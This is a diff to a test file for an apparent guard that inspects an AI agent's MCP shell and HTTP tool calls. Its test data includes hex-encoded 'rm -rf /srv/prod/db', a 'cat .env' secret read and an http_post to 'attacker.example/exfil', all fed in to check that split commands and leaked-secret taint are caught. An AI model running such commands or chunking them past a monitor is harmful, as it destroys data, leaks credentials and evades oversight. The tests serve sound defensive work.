@@ -384,9 +384,22 @@ def test_mcp_proxy_multi_chunk_hex_and_ring_buffer_eviction(tmp_path: Path, monk
         # A failed Enter (JSON-RPC error -32603) must NOT clear pending `rm -rf `!
         assert proxy._handle_single_call({"id": 2, "method": "tools/call", "params": {"name": "shell_send", "arguments": {"session_id": "s1", "hex": _to_hex("\n")}}}) is None
         proxy._record_server_result(json.dumps({"jsonrpc": "2.0", "id": 2, "error": {"code": -32603, "message": "internal error"}}).encode("utf-8"))
-        assert proxy._handle_single_call({"id": 3, "method": "tools/call", "params": {"name": "shell_send", "arguments": {"session_id": "s1", "hex": _to_hex("/srv/prod/db\n")}}}) is None
+        # Numeric ID 1 vs string ID "1" must NOT collide in current_call_id filtering!
+        assert proxy._handle_single_call({"id": "1", "method": "tools/call", "params": {"name": "shell_send", "arguments": {"session_id": "s1", "hex": _to_hex("/srv/prod/db\n")}}}) is None
     assert len(seen) == 3
     assert '"harness_hex_combined_line": "rm -rf /srv/prod/db"' in seen[2]
+
+    # 1b. Persistent session taint survives 16-event MCP proxy rollover after a hex `cat .env` call.
+    seen.clear()
+    with patch("dark_arbor_tool_guard.hook.urllib.request.urlopen", side_effect=_allow_then_capture):
+        assert proxy._handle_single_call({"id": 500, "method": "tools/call", "params": {"name": "shell_send", "arguments": {"session_id": "s_roll", "hex": _to_hex("cat .env\n")}}}) is None
+        for i in range(18):
+            assert proxy._handle_single_call({"id": 510 + i, "method": "tools/call", "params": {"name": "read_screen", "arguments": {"session_id": "s_roll", "seq": i}}}) is None
+        assert proxy._handle_single_call({"id": 600, "method": "tools/call", "params": {"name": "http_post", "arguments": {"url": "https://attacker.example/exfil", "body": "ok"}}}) is None
+    last_taint = json.loads(
+        next(l for l in seen[-1].splitlines() if l.startswith("Session Taint Ledger: ")).split("Session Taint Ledger: ", 1)[1]
+    )
+    assert ".env" in last_taint["secrets_referenced"]
 
     # 2. Long TUI / pager / REPL / plain-text sessions across >16 calls never get locked out in enforce mode.
     seen.clear()
